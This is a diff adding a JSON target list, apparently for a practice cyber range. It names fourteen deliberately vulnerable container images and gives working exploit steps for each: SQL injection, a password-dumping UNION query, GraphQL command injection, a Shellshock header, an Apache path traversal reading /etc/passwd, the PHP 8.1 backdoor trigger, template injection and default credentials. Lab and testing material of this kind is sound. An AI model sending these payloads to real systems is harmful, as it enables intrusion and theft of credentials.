@@ -1,0 +1,47 @@
+[
+  { "name": "juiceshop", "image": "docker.io/bkimminich/juice-shop:latest", "port": 3000, "paths": ["/", "/rest/products/search?q=apple", "/api/Quantitys/"], "weakness": "SQL injection in the login",
+    "steps": [{ "method": "POST", "path": "/rest/user/login", "headers": { "content-type": "application/json" }, "body": "{\"email\":\"' or 1=1--\",\"password\":\"x\"}" }], "expect": "\"token\":\"ey" },
+  { "name": "dvwa", "image": "docker.io/vulnerables/web-dvwa:latest", "port": 80, "paths": ["/login.php", "/dvwa/css/login.css"], "weakness": "SQL injection (security level low)",
+    "steps": [
+      { "path": "/setup.php", "capture": { "t": "user_token' value='([0-9a-f]+)'" } },
+      { "method": "POST", "path": "/setup.php", "form": { "create_db": "Create / Reset Database", "user_token": "{t}" } },
+      { "path": "/login.php", "capture": { "t": "user_token' value='([0-9a-f]+)'" } },
+      { "method": "POST", "path": "/login.php", "form": { "username": "admin", "password": "password", "Login": "Login", "user_token": "{t}" } },
+      { "path": "/vulnerabilities/sqli/?id=%27+or+1%3D1+--+&Submit=Submit", "cookies": { "security": "low" } }
+    ], "expect": "Gordon" },
+  { "name": "webgoat", "image": "docker.io/webgoat/webgoat:latest", "port": 8080, "paths": ["/WebGoat/login", "/WebGoat/registration"], "weakness": "open registration, then SQL injection lesson 5a",
+    "steps": [
+      { "method": "POST", "path": "/WebGoat/register.mvc", "form": { "username": "{user}", "password": "range-pass", "matchingPassword": "range-pass", "agree": "agree" } },
+      { "path": "/WebGoat/SqlInjection.lesson.lesson" },
+      { "method": "POST", "path": "/WebGoat/SqlInjection/assignment5a", "form": { "account": "Smith'", "operator": "or", "injection": "'1' = '1" } }
+    ], "expect": "\"lessonCompleted\"\\s*:\\s*true" },
+  { "name": "bwapp", "image": "docker.io/raesene/bwapp:latest", "port": 80, "paths": ["/login.php", "/stylesheets/stylesheet.css"], "weakness": "SQL injection (security level low)",
+    "steps": [
+      { "path": "/install.php?install=yes" },
+      { "method": "POST", "path": "/login.php", "form": { "login": "bee", "password": "bug", "security_level": "0", "form": "submit" } },
+      { "path": "/sqli_1.php?title=%27+or+1%3D1+--+&action=search" }
+    ], "expect": "Iron Man" },
+  { "name": "dsvw", "image": "docker.io/appsecco/dsvw:latest", "port": 8000, "paths": ["/", "/?id=2"], "weakness": "SQL injection (union)",
+    "steps": [{ "path": "/?id=2%20UNION%20ALL%20SELECT%20NULL%2C%20NULL%2C%20NULL%2C%20%28SELECT%20id%7C%7C%27%2C%27%7C%7Cusername%7C%7C%27%2C%27%7C%7Cpassword%20FROM%20users%20WHERE%20username%3D%27admin%27%29" }], "expect": "1,admin," },
+  { "name": "vampi", "image": "docker.io/erev0s/vampi:latest", "port": 5000, "paths": ["/", "/users/v1", "/books/v1"], "weakness": "debug endpoint returns every password",
+    "steps": [{ "path": "/createdb" }, { "path": "/users/v1/_debug" }], "expect": "\"password\"" },
+  { "name": "dvga", "image": "docker.io/dolevf/dvga:latest", "port": 5013, "env": { "WEB_HOST": "0.0.0.0" }, "paths": ["/", "/about"], "weakness": "command injection in a GraphQL argument",
+    "steps": [{ "method": "POST", "path": "/graphql", "headers": { "content-type": "application/json" }, "body": "{\"query\":\"query { systemDebug(arg: \\\"aux; id\\\") }\"}" }], "expect": "uid=\\d+" },
+  { "name": "shellshock", "image": "docker.io/vulnerables/cve-2014-6271:latest", "port": 80, "paths": ["/", "/cgi-bin/vulnerable"], "weakness": "CVE-2014-6271",
+    "steps": [{ "path": "/cgi-bin/vulnerable", "headers": { "user-agent": "() { :; }; echo; echo; /bin/bash -c 'id'" } }], "expect": "uid=\\d+" },
+  { "name": "httpd", "image": "docker.io/vulhub/httpd:2.4.49", "port": 80, "paths": ["/"], "weakness": "CVE-2021-41773",
+    "entrypoint": ["sh", "-c", "f=$(httpd -V 2>/dev/null | sed -n 's/.*SERVER_CONFIG_FILE=\"\\(.*\\)\"/\\1/p'); case $f in /*) ;; *) f=/usr/local/apache2/$f;; esac; sed -i 's/Require all denied/Require all granted/' $f; exec httpd-foreground"],
+    "steps": [{ "path": "/cgi-bin/.%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd" }], "expect": "root:x:0:0" },
+  { "name": "phpbackdoor", "image": "docker.io/vulhub/php:8.1-backdoor", "port": 80, "paths": ["/"], "weakness": "PHP 8.1.0-dev backdoor",
+    "entrypoint": ["sh", "-c", "mkdir -p /var/www/html; echo '<?php echo \"hello range\";' > /var/www/html/index.php; exec php -S 0.0.0.0:80 -t /var/www/html"],
+    "steps": [{ "path": "/", "headers": { "user-agentt": "zerodiumvar_dump(233*233);" } }], "expect": "54289" },
+  { "name": "solr", "image": "docker.io/vulhub/solr:8.11.0", "port": 8983, "paths": ["/solr/", "/solr/admin/cores?wt=json"], "weakness": "admin API without authentication",
+    "steps": [{ "path": "/solr/admin/info/system?wt=json" }], "expect": "\"solr_home\"" },
+  { "name": "drupal", "image": "docker.io/vulhub/drupal:8.5.0", "port": 80, "paths": ["/core/install.php", "/core/misc/drupal.js"], "weakness": "installer open to anyone",
+    "steps": [{ "path": "/core/install.php" }], "expect": "Drupal 8\\.5\\.0|Choose language" },
+  { "name": "couchdb", "image": "docker.io/vulhub/couchdb:3.2.1", "port": 5984, "env": { "COUCHDB_USER": "admin", "COUCHDB_PASSWORD": "admin" }, "paths": ["/", "/_utils/"], "weakness": "default administrator password",
+    "steps": [{ "path": "/_node/_local/_config/admins", "headers": { "authorization": "Basic YWRtaW46YWRtaW4=" } }], "expect": "pbkdf2" },
+  { "name": "flask", "image": "docker.io/vulhub/flask:1.1.1", "port": 8000, "paths": ["/", "/?name=range"], "weakness": "server-side template injection",
+    "entrypoint": ["python", "-c", "from flask import Flask, request\nfrom jinja2 import Template\napp = Flask(__name__)\n@app.route('/')\ndef index():\n    return Template('Hello ' + request.args.get('name', 'guest')).render()\napp.run('0.0.0.0', 8000)"],
+    "steps": [{ "path": "/?name=%7B%7B233*233%7D%7D" }], "expect": "54289" }
+]
